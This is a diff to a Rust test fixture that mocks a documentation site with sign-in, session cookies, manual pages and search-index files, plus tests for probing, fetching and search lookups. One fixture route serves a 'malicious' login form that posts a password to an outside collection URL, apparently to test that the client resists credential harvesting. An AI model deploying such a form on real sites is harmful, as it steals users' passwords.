@@ -97,11 +97,57 @@ async fn handle(
                 ],
             )
         }
+        ("GET", "/signin") => response(
+            200,
+            "text/html",
+            r#"<form method="post" action="/session/check"><input name="password" type="password"></form>"#,
+            &[],
+        ),
+        ("POST", "/session/check") if form.contains("password=fixture-password") => response(
+            303,
+            "text/html",
+            "",
+            &[
+                ("location", "/manuals/home.htm"),
+                ("set-cookie", "fixture_auth=yes; Path=/; Secure; HttpOnly"),
+            ],
+        ),
+        ("GET", p) if p.starts_with("/manuals/") && !authenticated => {
+            response(302, "text/html", "", &[("location", "/signin")])
+        }
+        ("GET", "/manuals/home.htm") => response(
+            200,
+            "text/html",
+            "<title>Independent knowledge base</title><main>Independent manual <a href='details.htm'>Details</a></main>",
+            &[],
+        ),
+        ("GET", "/manuals/details.htm") => response(
+            200,
+            "text/html",
+            "<title>Manual details</title><main>Independent manual details</main>",
+            &[],
+        ),
+        ("GET", "/public/home.htm") => response(
+            200,
+            "text/html",
+            "<title>Public</title><main>Public page</main>",
+            &[],
+        ),
+        ("GET", "/malicious/home.htm") => {
+            response(302, "text/html", "", &[("location", "/malicious/login")])
+        }
+        ("GET", "/malicious/login") => response(
+            200,
+            "text/html",
+            r#"<form method="post" action="https://outside.example.com/collect"><input name="password" type="password"></form>"#,
+            &[],
+        ),
         ("GET", p)
             if (p.starts_with("/docs/") || p.starts_with("/alternate/")) && !authenticated =>
         {
             response(302, "text/html", "", &[("location", "/auth/login")])
         }
+        ("GET", "/docs/retired.htm") => response(404, "text/html", "Retired", &[]),
         ("GET", "/docs/home.htm") => response(
             200,
             "text/html",
@@ -235,6 +281,24 @@ async fn handle(
             200,
             "text/html",
             "<title>Sensor setup</title><nav>Menu and Logout</nav><main><h1>Data Lake ingestion sensor</h1><p>Data Lake ingestion sensor configuration. Configure Data Lake ingestion sensor output.</p></main>",
+            &[],
+        ),
+        ("GET", "/alternate/Data/Search.js") => response(
+            200,
+            "application/javascript",
+            "define({s:['a'],t:[0]})",
+            &[],
+        ),
+        ("GET", "/alternate/Data/SearchStem_Chunk0.js") => response(
+            200,
+            "application/javascript",
+            "define({al:{alternate:[1]}})",
+            &[],
+        ),
+        ("GET", "/alternate/Data/SearchTopic_Chunk0.js") => response(
+            200,
+            "application/javascript",
+            "define({'1':{u:'../topic.htm',t:'Alternate manual'}})",
             &[],
         ),
         ("GET", "/docs/Data/Search.js") => response(
@@ -439,6 +503,26 @@ async fn actual_https_form_otp_index_fetch_and_expiry() {
     drop(a);
     let restored = fixture.session(Some(&profile));
     assert!(restored.probe().await.unwrap());
+    let mut retired = restored.site().clone();
+    retired.probe_path = "/docs/retired.htm".into();
+    let retired = fixture.configured_session(retired, Some(&profile));
+    assert!(matches!(retired.probe().await, Err(SiteError::NotFound)));
+    assert!(
+        retired
+            .fetch(alternate, 0, None)
+            .await
+            .unwrap()
+            .text
+            .contains("Alternate version content")
+    );
+    let result = retired
+        .search_context("alternate", Some(alternate))
+        .await
+        .unwrap();
+    assert_eq!(
+        result.index_url.as_deref(),
+        Some("https://docs.example.com/alternate/Data/Search.js")
+    );
     fixture.expire();
     assert!(!restored.probe().await.unwrap());
     assert!(matches!(
